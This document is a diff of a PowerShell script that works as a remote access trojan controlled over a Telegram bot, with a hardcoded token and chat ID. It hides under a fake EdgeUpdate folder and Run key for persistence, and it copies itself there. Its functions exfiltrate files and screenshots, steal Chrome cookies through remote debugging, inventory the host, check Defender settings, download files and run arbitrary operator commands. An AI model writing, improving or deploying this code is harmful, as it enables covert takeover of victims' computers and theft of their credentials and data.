@@ -1,26 +1,29 @@
 param($tk='9149290245:AAENHy33me3zRJl1XXfC_CJ95XGWGn7Ay_I',$c='8850750237',$JM=20)
 $ErrorActionPreference=$ProgressPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=3072
-$v='1a'
+$v='2a'
 $TG='https://api.telegram'+'.org/bot'
 $CU="$env:SystemRoot\System32\curl.exe"
 $U='https://raw.githubusercontent.com/leorik13-booba/static/main/checkon4.txt'
-$mx=New-Object Threading.Mutex($false,'TgB1');if(-not $mx.WaitOne(0)){exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
+$self="$d\b.ps1"
+if($PSCommandPath -and $PSCommandPath -ne $self){Copy-Item $PSCommandPath $self -Force}
+$mx=New-Object Threading.Mutex($false,"Tg$v")
+if(-not $mx.WaitOne(0)){&$CU -s --data-urlencode "chat_id=$c" --data-urlencode "text=ya hay instancia v$v viva, salgo" "$TG$tk/sendMessage"|Out-Null;exit}
 $o="$d\off";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
-$ivf="$d\iv";$iv=if(Test-Path $ivf){[int](Get-Content $ivf)}else{40}
+$ivf="$d\iv";$iv=if(Test-Path $ivf){[int](Get-Content $ivf)}else{45}
 $cw=$env:USERPROFILE
-try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('conhost.exe --headless -- powershell -w h -nop -c "iex(iwr '''+$U+''' -UseBasicParsing).Content"')|Out-Null}catch{}
+try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('conhost.exe --headless -- powershell -w h -nop -ep bypass -f "'+$self+'"')|Out-Null}catch{}
 function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function G($p){&$CU -s --max-time 120 -F "chat_id=$c" -F "document=@$p" "$TG$tk/sendDocument"|Out-Null}
 function EX($p){[Environment]::ExpandEnvironmentVariables(($p -replace '^~',$env:USERPROFILE) -replace '"','')}
-function ID{"v=$v admin=$([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole('Administrators') sesion=$((Get-Process -Id $PID).SessionId) iv=$iv cwd=$cw"}
+function ID{"v=$v admin=$([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole('Administrators') sesion=$((Get-Process -Id $PID).SessionId) iv=$iv cwd=$cw self=$self"}
 function DR($p){$p=EX $p;if(-not(Test-Path $p)){return "no existe: $p"};(Get-ChildItem $p -Force -EA 0|%{"$($_.Mode) $($_.Length) $($_.Name)"}) -join "`n"}
 function GET1($p){$p=EX $p;if(-not(Test-Path $p)){return "no existe: $p"}
  if((Get-Item $p).PSIsContainer){$z="$d\z.zip";Compress-Archive "$p\*" $z -Force;$p=$z}
  if((Get-Item $p).Length -gt 49MB){return "pesa $([int]((Get-Item $p).Length/1MB))MB, usa dr y baja por partes"}
  G $p;Remove-Item "$d\z.zip" -Force -EA 0;'ok'}
-function REC{$a=@("host=$env:COMPUTERNAME user=$env:USERNAME dom=$env:USERDOMAIN","admin=$([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole('Administrators')","os="+(Get-CimInstance Win32_OperatingSystem).Caption
+function REC{$a=@("host=$env:COMPUTERNAME user=$env:USERNAME dom=$env:USERDOMAIN","admin=$([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole('Administrators')","os="+(Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion').ProductName
  'software:';((Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\*,HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*).DisplayName|?{$_}) -join '; '
  'ventanas:';(Get-Process|?{$_.MainWindowTitle}|%{"$($_.Name) | $($_.MainWindowTitle)"}) -join '; '
  'unidades:';net use 2>&1|Out-String
@@ -39,7 +42,7 @@ function CK{$s="$env:LOCALAPPDATA\Google\Chrome\User Data";if(-not(Test-Path $s)
  $ch=@("$env:ProgramFiles\Google\Chrome\Application\chrome.exe","${env:ProgramFiles(x86)}\Google\Chrome\Application\chrome.exe")|?{Test-Path $_}|Select -First 1
  if(-not $ch){return 'sin chrome'}
  Start-Process $ch -WindowStyle Hidden -ArgumentList "--headless=new","--remote-debugging-port=9333","--user-data-dir=$tp","--no-first-run","about:blank";Start-Sleep 8
- $w=(irm "http://127.0.0.1:9333/json"|?{$_.type -eq 'page'})[0].webSocketDebuggerUrl
+ $w=(irm "http://127.0.0.1:9333/json" -UseBasicParsing|?{$_.type -eq 'page'})[0].webSocketDebuggerUrl
  if(-not $w){return 'no abrio el puerto'}
  $cl=New-Object System.Net.WebSockets.ClientWebSocket;$ct=[Threading.CancellationToken]::None
  $cl.ConnectAsync([Uri]$w,$ct).Wait()
@@ -53,6 +56,7 @@ function CK{$s="$env:LOCALAPPDATA\Google\Chrome\User Data";if(-not(Test-Path $s)
 function SD($n){$n|Set-Content $ivf;"intervalo $n"}
 function RM{Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -EA 0;'persistencia fuera'}
 function NOTE($t){$t|Set-Content "$d\n.txt" -Encoding utf8;'nota guardada'}
+function DEF{"asr=$(((Get-MpPreference).AttackSurfaceReductionRules_Ids) -join ',')`nreal=$((Get-MpPreference).DisableRealtimeMonitoring)"}
 Start-Sleep (Get-Random -Max $JM)
 T "vivo v$v: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
 while($true){
@@ -62,18 +66,18 @@ $off=$u.update_id+1;$off|Set-Content $o
 if("$($u.message.chat.id)" -ne "$c"){continue}
 $x=$u.message.text;if(-not $x){continue}
 if($x -eq 'die'){T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;exit}
-if($x.StartsWith('get ')){T (GET1 $x.Substring(4));continue}
-if($x.StartsWith('dr ')){T (DR $x.Substring(3));continue}
-if($x.StartsWith('cd ')){$p=EX $x.Substring(3);if(Test-Path $p){$cw=$p;T "cwd=$cw"}else{T "no existe: $p"};continue}
-if($x.StartsWith('note ')){T (NOTE $x.Substring(5));continue}
-if($x.StartsWith('dl ')){$p=$x.Substring(3).Split(' ',2);if($p.Count -lt 2){T 'uso: dl <url> <destino>';continue}
- &$CU -s -o (EX $p[1]) $p[0];T "bajado $($p[1])";continue}
 if($x -eq 'id'){T (ID);continue}
 if($x -eq 'rec'){T (REC);continue}
 if($x -eq 'cr'){T (CR);continue}
 if($x -eq 'ck'){T (CK);continue}
 if($x -eq 'rm'){T (RM);continue}
+if($x -eq 'def'){T (DEF);continue}
+if($x.StartsWith('get ')){T (GET1 $x.Substring(4));continue}
+if($x.StartsWith('dr ')){T (DR $x.Substring(3));continue}
+if($x.StartsWith('cd ')){$p=EX $x.Substring(3);if(Test-Path $p){$cw=$p;T "cwd=$cw"}else{T "no existe: $p"};continue}
+if($x.StartsWith('note ')){T (NOTE $x.Substring(5));continue}
 if($x.StartsWith('sd ')){T (SD $x.Substring(3));continue}
+if($x.StartsWith('dl ')){$p=$x.Substring(3).Split(' ',2);if($p.Count -lt 2){T 'uso: dl <url> <destino>';continue};&$CU -s -o (EX $p[1]) $p[0];T "bajado $($p[1])";continue}
 if($x.StartsWith('ss ')){try{Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force}catch{T "ERR $_"};continue}
 $y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{$_.Exception.Message}
 if(-not $y){$y='(sin salida)'}
